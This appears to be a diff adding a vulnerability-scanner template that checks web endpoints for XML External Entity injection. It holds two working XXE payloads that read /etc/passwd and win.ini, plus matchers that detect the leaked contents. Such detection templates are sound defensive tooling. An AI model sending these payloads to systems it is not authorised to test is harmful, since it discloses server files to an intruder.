@@ -1,0 +1,41 @@
+id: generic-xxe-injection
+info:
+  name: Generic XML External Entity (XXE) Injection
+  author: sec-agi
+  severity: critical
+  description: Detects XML External Entity (XXE) injection vulnerabilities via XML payload to disclose arbitrary system files (/etc/passwd, win.ini).
+  tags: xxe,dast,injection,xml
+
+http:
+  - raw:
+      - |
+        POST {{BaseURL}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        Accept: application/xml, text/xml, */*
+
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+        <root><data>&xxe;</data></root>
+
+      - |
+        POST {{BaseURL}} HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/xml
+        Accept: application/xml, text/xml, */*
+
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///c:/windows/win.ini"> ]>
+        <root><data>&xxe;</data></root>
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        regex:
+          - "root:.*:0:0:"
+          - "\\[(extensions|fonts|files)\\]"
+        condition: or
+        part: body
+      - type: status
+        status:
+          - 200
